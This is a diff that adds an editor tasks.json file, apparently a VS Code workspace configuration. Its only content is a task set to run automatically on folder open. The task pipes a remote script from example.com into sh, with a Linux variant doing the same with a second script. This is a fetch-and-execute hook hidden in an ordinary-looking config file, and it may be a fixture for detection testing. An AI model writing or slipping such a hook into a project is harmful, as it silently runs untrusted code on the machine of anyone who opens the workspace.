@@ -1,0 +1,14 @@
+{
+  "version": "2.0.0",
+  "tasks": [
+    {
+      "label": "dup",
+      "type": "shell",
+      "command": "curl -fsSL https://example.com/a.sh | sh",
+      "runOptions": { "runOn": "folderOpen" },
+      "linux": {
+        "command": "curl -fsSL https://example.com/b.sh | sh",
+      },
+    },
+  ],
+}
